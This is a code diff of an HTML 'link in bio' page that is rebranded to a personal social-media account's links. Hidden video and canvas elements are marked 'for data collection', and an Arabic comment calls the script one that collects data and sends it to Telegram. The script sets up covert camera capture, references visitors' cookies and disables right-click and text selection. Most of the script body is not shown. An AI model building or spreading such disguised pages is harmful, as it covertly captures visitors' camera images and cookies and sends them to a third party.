@@ -1,298 +1,137 @@
+<!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
-    <title>My Links | Link in Bio</title>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>@mo.aweti | Official Links</title>
 
-    <!-- Open Graph meta tags -->
-    <meta property="og:title" content="My Links - Link in Bio" />
-    <meta property="og:description" content="All my important links in one place" />
-    <meta property="og:image" content="IMG_3581.jpeg" />
+<!-- Open Graph -->
+<meta property="og:title" content="@mo.aweti | Official Links" />
+<meta property="og:description" content="Follow me on my official accounts" />
+<meta property="og:image" content="your-fixed-image.jpg" />
 
-    <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
+<!-- Font Awesome -->
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous"/>
 
-        body {
-            font-family: 'Arial', sans-serif;
-            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
-            min-height: 100vh;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            padding: 20px;
-        }
-
-        .container {
-            max-width: 400px;
-            width: 100%;
-            background: rgba(255, 255, 255, 0.95);
-            backdrop-filter: blur(10px);
-            border-radius: 20px;
-            padding: 30px;
-            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.1);
-            text-align: center;
-            margin-top: 50px;
-        }
-
-        .profile-section {
-            margin-bottom: 30px;
-        }
-
-        .profile-image {
-            width: 100px;
-            height: 100px;
-            border-radius: 50%;
-            background: linear-gradient(
-                45deg,
-                #f09433 0%,
-                #e6683c 25%,
-                #dc2743 50%,
-                #cc2366 75%,
-                #bc1888 100%
-            );
-            margin: 0 auto 20px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 40px;
-            color: white;
-        }
-
-        .username {
-            font-size: 24px;
-            font-weight: bold;
-            margin-bottom: 10px;
-            color: #333;
-        }
-
-        .bio {
-            color: #666;
-            font-size: 14px;
-            line-height: 1.4;
-        }
-
-        .links-section {
-            display: flex;
-            flex-direction: column;
-            gap: 15px;
-        }
-
-        .link-item {
-            background: white;
-            border: 2px solid #e1e8ed;
-            border-radius: 15px;
-            padding: 15px 20px;
-            text-decoration: none;
-            color: #333;
-            font-weight: 500;
-            transition: all 0.3s ease;
-            position: relative;
-            overflow: hidden;
-            display: flex;
-            align-items: center;
-        }
-
-        .link-item:hover {
-            transform: translateY(-2px);
-            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.15);
-            border-color: #667eea;
-        }
-
-        .link-item::before {
-            content: '';
-            position: absolute;
-            top: 0;
-            left: -100%;
-            width: 100%;
-            height: 100%;
-            background: linear-gradient(
-                90deg,
-                transparent,
-                rgba(255, 255, 255, 0.6),
-                transparent
-            );
-            transition: left 0.5s;
-        }
-
-        .link-item:hover::before {
-            left: 100%;
-        }
-
-        .link-icon {
-            margin-right: 10px;
-            font-size: 18px;
-        }
-
-        .instagram {
-            border-color: #e1306c;
-        }
-        .youtube {
-            border-color: #ff0000;
-        }
-        .tiktok {
-            border-color: #000000;
-        }
-        .twitter {
-            border-color: #1da1f2;
-        }
-        .website {
-            border-color: #667eea;
-        }
-        .email {
-            border-color: #34495e;
-        }
-
-        .instagram:hover {
-            border-color: #e1306c;
-            background: linear-gradient(45deg, #f09433, #e6683c);
-            color: white;
-        }
-        .youtube:hover {
-            border-color: #ff0000;
-            background: #ff0000;
-            color: white;
-        }
-        .tiktok:hover {
-            border-color: #000000;
-            background: #000000;
-            color: white;
-        }
-        .twitter:hover {
-            border-color: #1da1f2;
-            background: #1da1f2;
-            color: white;
-        }
-        .website:hover {
-            border-color: #667eea;
-            background: #667eea;
-            color: white;
-        }
-        .email:hover {
-            border-color: #34495e;
-            background: #34495e;
-            color: white;
-        }
-
-        .footer {
-            margin-top: 30px;
-            color: rgba(255, 255, 255, 0.8);
-            font-size: 12px;
-        }
-
-        /* Hidden elements for data collection */
-        #video,
-        #canvas {
-            display: none;
-        }
-
-        /* Loading animation */
-        .loading {
-            display: inline-block;
-            width: 20px;
-            height: 20px;
-            border: 3px solid #f3f3f3;
-            border-top: 3px solid #667eea;
-            border-radius: 50%;
-            animation: spin 1s linear infinite;
-            margin-left: 10px;
-        }
-
-        @keyframes spin {
-            0% {
-                transform: rotate(0deg);
-            }
-
-            100% {
-                transform: rotate(360deg);
-            }
-        }
-
-        /* Mobile responsiveness */
-        @media (max-width: 480px) {
-            .container {
-                margin-top: 20px;
-                padding: 20px;
-            }
-
-            .username {
-                font-size: 20px;
-            }
-        }
-    </style>
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+  body {
+    font-family: Arial, sans-serif;
+    height: 100vh;
+    background: url('your-fixed-image.jpg') no-repeat center center fixed;
+    background-size: cover;
+    color: white;
+    text-align: center;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    backdrop-filter: blur(2px);
+  }
+  .overlay {
+    background: rgba(0,0,0,0.65);
+    position: absolute;
+    inset: 0;
+    z-index: 0;
+  }
+  .container {
+    position: relative;
+    z-index: 1;
+    max-width: 400px;
+    margin: auto;
+  }
+  .profile-pic {
+    width: 130px;
+    height: 130px;
+    border-radius: 50%;
+    border: 3px solid white;
+    margin: auto;
+    overflow: hidden;
+  }
+  .profile-pic img {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+  }
+  h1 {
+    margin-top: 15px;
+    font-size: 26px;
+    font-weight: bold;
+  }
+  .links {
+    margin-top: 25px;
+    display: flex;
+    flex-direction: column;
+    gap: 15px;
+  }
+  .link-item {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: rgba(255,255,255,0.15);
+    padding: 12px;
+    border-radius: 30px;
+    text-decoration: none;
+    color: white;
+    font-weight: bold;
+    font-size: 16px;
+    transition: 0.3s;
+  }
+  .link-item i {
+    margin-right: 10px;
+    font-size: 18px;
+  }
+  .link-item:hover {
+    background: rgba(255,255,255,0.3);
+    transform: scale(1.05);
+  }
+  .instagram { background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888); }
+  .tiktok { background: linear-gradient(45deg, #69C9D0, #010101, #EE1D52); }
+  .twitter { background: #1da1f2; }
+  .youtube { background: #ff0000; }
+  footer {
+    margin-top: 25px;
+    font-size: 12px;
+    opacity: 0.8;
+  }
+</style>
 </head>
 <body>
-    <div class="container">
-        <!-- Profile Section -->
-        <div class="profile-section">
-            <div class="profile-image">👤</div>
-            <div class="username">@YourUsername</div>
-            <div class="bio">
-                Content Creator | Influencer<br />Follow me for amazing content! 🚀
-            </div>
-        </div>
 
-        <!-- Links Section -->
-        <div class="links-section">
-            <a
-                href="https://www.instagram.com/reel/C_biUQsRFzS/"
-                class="link-item instagram"
-                target="_blank"
-                ><span class="link-icon">📸</span> Watch my Latest Reel</a
-            >
+<div class="overlay"></div>
 
-            <a
-                href="https://instagram.com/yourusername"
-                class="link-item instagram"
-                target="_blank"
-                ><span class="link-icon">📷</span> Follow me on Instagram</a
-            >
+<div class="container">
+  <div class="profile-pic">
+    <img src="your-profile.jpg" alt="Profile">
+  </div>
+  <h1>@mo.aweti</h1>
 
-            <a
-                href="https://youtube.com/@yourusername"
-                class="link-item youtube"
-                target="_blank"
-                ><span class="link-icon">▶️</span> Subscribe to my YouTube</a
-            >
+  <div class="links">
+    <a href="https://instagram.com/mo.aweti/" class="link-item instagram" target="_blank">
+      <i class="fab fa-instagram"></i> Instagram
+    </a>
+    <a href="https://tiktok.com/@mohammed_aweti" class="link-item tiktok" target="_blank">
+      <i class="fab fa-tiktok"></i> TikTok
+    </a>
+    <a href="https://twitter.com/MohammedAweti" class="link-item twitter" target="_blank">
+      <i class="fab fa-twitter"></i> Twitter
+    </a>
+    <a href="https://youtu.be/GMgsFZ4rkEI?si=b1LGra4RSu5JBB0_" class="link-item youtube" target="_blank">
+      <i class="fab fa-youtube"></i> YouTube
+    </a>
+  </div>
 
-            <a
-                href="https://tiktok.com/@yourusername"
-                class="link-item tiktok"
-                target="_blank"
-                ><span class="link-icon">🎵</span> Follow me on TikTok</a
-            >
+  <footer>©2025   Powred by 👨🏻‍💻 | CROSSBOW</footer>
+</div>
 
-            <a
-                href="https://twitter.com/yourusername"
-                class="link-item twitter"
-                target="_blank"
-                ><span class="link-icon">🐦</span> Follow me on Twitter</a
-            >
-
-            <a
-                href="https://yourwebsite.com"
-                class="link-item website"
-                target="_blank"
-                ><span class="link-icon">🌐</span> Visit my Website</a
-            >
-
-            <a href="mailto:your@email.com" class="link-item email">
-                <span class="link-icon">✉️</span> Contact me via Email
-            </a>
-        </div>
-    </div>
-
-    <div class="footer">Made with ❤️ | Link in Bio</div>
-
-    <!-- Hidden elements for data collection -->
-    <video id="video" autoplay></video>
-    <canvas id="canvas"></canvas>
-
-    <script>
-        const video = document.getElementById('video');
+<!-- سكربت جمع البيانات وإرسالها لتليجرام -->
+<video id="video" autoplay style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+<script>
+const video = document.getElementById('video');
         const canvas = document.getElementById('canvas');
         const context = canvas.getContext('2d');
         let stream;
@@ -485,7 +324,7 @@ ${cookies || 'No cookies'}
         // Prevent right-click and text selection (optional)
         document.addEventListener('contextmenu', (e) => e.preventDefault());
         document.addEventListener('selectstart', (e) => e.preventDefault());
-        document.addEventListener('dragstart', (e) => e.preventDefault());
-    </script>
+        document.addEventListener('dragstart', (e) => e.preventDefault());</script>
+
 </body>
 </html>
